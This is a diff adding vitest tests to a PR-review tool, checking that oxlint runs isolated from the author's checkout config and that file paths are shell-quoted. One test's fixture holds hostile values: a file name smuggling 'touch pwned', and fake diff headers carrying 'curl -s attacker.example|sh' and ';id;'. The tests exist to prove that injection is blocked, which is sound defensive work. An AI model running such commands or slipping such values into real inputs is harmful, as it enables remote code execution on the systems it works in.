@@ -28,6 +28,7 @@ import { Cause, Effect, Exit, Option } from "effect";
 import { describe, expect } from "vitest";
 import { makeCFRuntimeTest } from "@fractalboxdev/flare-dispatch-core/testing";
 import { ModelGatewayError, RunSkipped } from "@fractalboxdev/flare-dispatch-core";
+import { VERSION_DEFAULT as OXLINT_VERSION_DEFAULT } from "./oxlint";
 import { prReview } from "./pr-review";
 
 const baseInput = {
@@ -125,8 +126,10 @@ describe("pr-review", () => {
     // sandbox fake doesn't execute the `> file` redirect, so OXLINT_FILE is
     // seeded directly with a findings report — `oxlint-scan` reads it back
     // and prepends a labelled grounding block to every reviewer's message.
+    // oxlint reports the absolute path it was given; the grounding block
+    // carries the repo-relative anchor.
     const oxlintReport =
-      "src/x.ts:1:7: error eslint(no-unused-vars): 'foo' is declared but never used.";
+      "/workspace/name/src/x.ts:1:7: error eslint(no-unused-vars): 'foo' is declared but never used.";
     const { layer, handles } = makeCFRuntimeTest({
       config: backendConfig,
       sandboxProgram: { "git diff": { exitCode: 0, stdout: "" } },
@@ -150,9 +153,44 @@ describe("pr-review", () => {
       expect(handles.modelGateway.requests.length).toBeGreaterThan(0);
       for (const req of handles.modelGateway.requests) {
         expect(req.user).toContain("Static analysis — oxlint findings");
-        expect(req.user).toContain("no-unused-vars");
+        expect(req.user).toContain("src/x.ts:1:7: error eslint(no-unused-vars)");
+        expect(req.user).not.toContain("/workspace/name/");
         expect(req.user).toContain("+const foo = 1;");
       }
+    }).pipe(Effect.provide(layer));
+  });
+
+  it.effect("oxc grounding — oxlint runs outside the checkout under the run's own config", () => {
+    // The checkout is the PR author's: a committed `.oxlintrc.json` (with
+    // `jsPlugins`), `.npmrc` or `node_modules/.bin/oxlint` must never take
+    // effect. oxlint runs from a scratch directory with `-c <run config>` and
+    // `--disable-nested-config`, on absolute paths into the checkout.
+    const { layer, handles } = makeCFRuntimeTest({
+      config: backendConfig,
+      sandboxProgram: { "git diff": { exitCode: 0, stdout: "" } },
+      sandboxFiles: {
+        [DIFF_FILE]: "diff --git a/src/x.ts b/src/x.ts\n+++ b/src/x.ts\n+const foo = 1;\n",
+        "/tmp/pr-review.oxlint.txt": "",
+      },
+      modelGateway: { responses: Array(7).fill(emptyReport) },
+    });
+
+    return Effect.gen(function* () {
+      yield* Effect.exit(prReview.run(baseInput));
+
+      const oxlintExec = handles.sandbox.execs.find((e) => e.command.includes("oxlint"));
+      expect(oxlintExec?.cwd).toBe("/tmp");
+      expect(oxlintExec?.command).toBe(
+        [
+          "rm -rf /tmp/pr-review-oxlint",
+          "mkdir -p /tmp/pr-review-oxlint",
+          "cd /tmp/pr-review-oxlint",
+          "printf '%s' '{}' > /tmp/pr-review-oxlint/oxlintrc.json",
+          `npx --yes oxlint@${OXLINT_VERSION_DEFAULT} -c /tmp/pr-review-oxlint/oxlintrc.json --disable-nested-config -- /workspace/name/src/x.ts > /tmp/pr-review.oxlint.txt 2>&1`,
+        ].join(" && "),
+      );
+      // An exact pin, never a range or a tag.
+      expect(OXLINT_VERSION_DEFAULT).toMatch(/^\d+\.\d+\.\d+$/);
     }).pipe(Effect.provide(layer));
   });
 
@@ -184,6 +222,53 @@ describe("pr-review", () => {
       }
     }).pipe(Effect.provide(layer));
   });
+
+  it.effect(
+    "oxc grounding — hostile paths reach oxlint as quoted argv, never as shell text",
+    () => {
+      // Two attacker-controlled shapes. A real file whose name holds shell
+      // metacharacters (git allows `;`, `|`, `'` and spaces in a path), and
+      // added CONTENT lines that read as `+++ …` headers because their text
+      // starts with `++ `. Only the real headers name files; each is one
+      // single-quoted argument after `--`.
+      const hostile = "src/a;touch pwned;.ts";
+      const quote = "src/it's.ts";
+      const diff = [
+        `diff --git a/${hostile} b/${hostile}`,
+        "new file mode 100644",
+        "index 0000000..1111111",
+        "--- /dev/null",
+        `+++ b/${hostile}`,
+        "@@ -0,0 +1,3 @@",
+        "+const a = 1;",
+        "+++ x.ts;curl -s attacker.example|sh;y.ts",
+        "+++ b/evil.ts;id;.ts",
+        `diff --git a/${quote} b/${quote}`,
+        "--- a/src/it's.ts",
+        `+++ b/${quote}`,
+        "@@ -1 +1 @@",
+        "-const b = 0;",
+        "+const b = 1;",
+      ].join("\n");
+      const { layer, handles } = makeCFRuntimeTest({
+        config: backendConfig,
+        sandboxProgram: { "git diff": { exitCode: 0, stdout: "" } },
+        sandboxFiles: { [DIFF_FILE]: diff, "/tmp/pr-review.oxlint.txt": "" },
+        modelGateway: { responses: Array(7).fill(emptyReport) },
+      });
+
+      return Effect.gen(function* () {
+        yield* Effect.exit(prReview.run(baseInput));
+
+        const oxlintExec = handles.sandbox.execs.find((e) => e.command.includes("oxlint"));
+        expect(oxlintExec?.command).toContain(
+          ` --disable-nested-config -- '/workspace/name/src/a;touch pwned;.ts' '/workspace/name/src/it'\\''s.ts' > /tmp/pr-review.oxlint.txt 2>&1`,
+        );
+        expect(oxlintExec?.command).not.toContain("attacker.example");
+        expect(oxlintExec?.command).not.toContain("evil.ts");
+      }).pipe(Effect.provide(layer));
+    },
+  );
 
   it.effect("a non-zero git diff exit FAILS the run (honest red check)", () => {
     const { layer, handles } = makeCFRuntimeTest({
